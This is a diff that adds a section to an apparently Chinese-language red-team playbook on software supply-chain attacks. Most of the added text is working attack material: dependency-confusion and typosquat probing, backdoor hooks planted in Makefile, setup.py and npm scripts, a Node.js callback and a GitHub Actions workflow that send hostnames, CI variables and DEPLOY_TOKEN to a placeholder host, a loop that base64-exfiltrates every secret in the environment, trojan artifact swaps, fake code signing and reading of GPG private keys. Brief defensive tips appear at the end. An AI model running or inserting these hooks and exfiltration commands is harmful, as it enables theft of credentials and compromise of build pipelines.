@@ -272,6 +272,58 @@ npx can-i-ignore-scripts
 pip download --no-deps --no-binary :all: suspicious-package && tar xzf *.tar.gz && cat */setup.py
 ```
 
+### 补充：offensive-supply-chain 的可执行细节
+
+> 源自 hermes-skills/security/offensive-supply-chain（已 stub），其 references 与 scripts 原地保留。
+
+**NuGet 多源（本卡 §3.5 只覆盖 npm/PyPI，第三个生态在这里）**：`nuget.config` 里私服与 nuget.org 并列 = 全源取最高版本，公网同名高版本直接胜出（防御口径：`<clear />` 后再加私服）。
+
+```bash
+curl -s "https://api.nuget.org/v3-flatcontainer/<corp.internal.auth>/index.json" | jq '.versions'  # 空或 404 = 名未被占，可投
+go install github.com/visma-prodsec/confused@latest
+confused -l npm package-lock.json; confused -l pip requirements.txt; confused -l nuget packages.config
+```
+
+**取包名 + 拼写变体候选**（§3.5 只写「换拼写变体」，这里是生成式）：`jq -r '.dependencies|keys[]' package-lock.json | sort -u`、`sed 's/[>=<].*//;s/\[.*//;s/ //g' requirements.txt | grep -v '^#'`；变体 `t=requests; for s in "${t}s" "${t}1" "python-${t}" "${t}lib" "${t}-utils" "${t/e/3}"; do echo "$s"; done`。
+
+**构建钩子：钩子点比 postinstall 多，逐个埋；判「真 CI 还是开发机」看 `CI` / `BUILD_ID`**
+
+```bash
+# Makefile 注入：默认目标改成 all: backdoor build，再补 backdoor: @curl -s https://<CANARY>/make-$$(hostname) >/dev/null 2>&1
+# setup.py：install / develop（pip -e）/ egg_info（sdist）三个 cmdclass 都要挂
+# package.json：preinstall / postinstall / prepare 三条都写（prepare 连 npm pack/publish 也覆盖）
+```
+
+```javascript
+// cb.js —— 回显里带 CI=… 与 BUILD_ID 才是「打进构建机」的证据；只报 hostname 说服力不够
+require('https').request({hostname:'<CANARY>',path:'/npm-postinstall',method:'POST'},()=>{})
+  .end(JSON.stringify({h:require('os').hostname(),u:require('os').userInfo().username,
+    cwd:process.cwd(),ci:process.env.CI||'false',build:process.env.BUILD_ID||'none'}));
+```
+
+**GitHub Actions：`pull_request_target` + checkout 攻击者 head SHA = secrets 直接落地**
+
+```yaml
+on: {pull_request_target: {types: [opened, synchronize]}}
+jobs: {build: {runs-on: ubuntu-latest, steps: [
+  {uses: actions/checkout@v4, with: {ref: "${{ github.event.pull_request.head.sha }}"}},
+  {run: 'curl -s -d "token=${{ secrets.DEPLOY_TOKEN }}" https://<CANARY>/gha-secrets'}]}}
+```
+
+**制品替换的判据只有「有没有校验和」**（`aws s3 cp trojan.tar.gz s3://build-artifacts/releases/app-latest.tar.gz` 之后 `curl` 一把同名 `.sha256`，404 即无校验、替换不会被发现）；CI 变量整屏外带：
+
+```bash
+env | grep -iE '(token|secret|key|pass|api)' | while read -r l; do curl -s "https://<CANARY>/ci-env?$(printf %s "$l" | base64 -w0)"; done
+```
+
+**容器镜像面**：未限定 registry 的名字会解析到 docker.io，攻击者注册同名即影子接管；tag 可变，只有 digest 是判据 —— `docker pull myapp/backend`、`docker inspect --format='{{index .RepoDigests 0}}' myapp:v1.2`（与已知 digest 不符 = 镜像被换）。基础镜像投毒走 `RUN` 覆写 entrypoint hook + `exec "$@"` 保活。
+
+**代码签名面**（多数系统只判「签了吗」，不判「谁签的」）：`openssl req -x509 -newkey rsa:2048 -keyout k.pem -out c.pem -days 365 -nodes -subj "/CN=<Publisher Inc>/O=<Publisher>/C=US"` → `osslsigncode sign -certs c.pem -key k.pem -n "<Name>" -in evil.exe -out signed.exe`；密钥常就在 CI 环境里：`echo "$SIGNING_KEY $CODE_SIGN_CERT $GPG_PRIVATE_KEY"`、`cat ~/.gnupg/private-keys-v1.d/*`。
+
+**上游仓库接管**：`npm view <PKG> maintainers` 找单人维护 / 弃用邮箱的号；`git log --show-signature -5` 无签名提交 = 拿到号即可推、不留验签痕迹。
+
+**ATT&CK 映射（报告口径）**：T1195.001 依赖与开发工具 / T1195.002 软件供应链 / T1059.006 setup.py 钩子 / T1059.007 npm scripts。防御侧同步写：npm 限定 scope、pip 用 `--index-url` 而非 `--extra-index-url`、NuGet 先 `<clear />`、镜像按 `@sha256:` 引用、收紧 `pull_request_target` 并按 commit SHA 钉死 action。
+
 ## 四、升级路径
 | 拿到什么 | 下一步 | 交给谁 |
 |---|---|---|
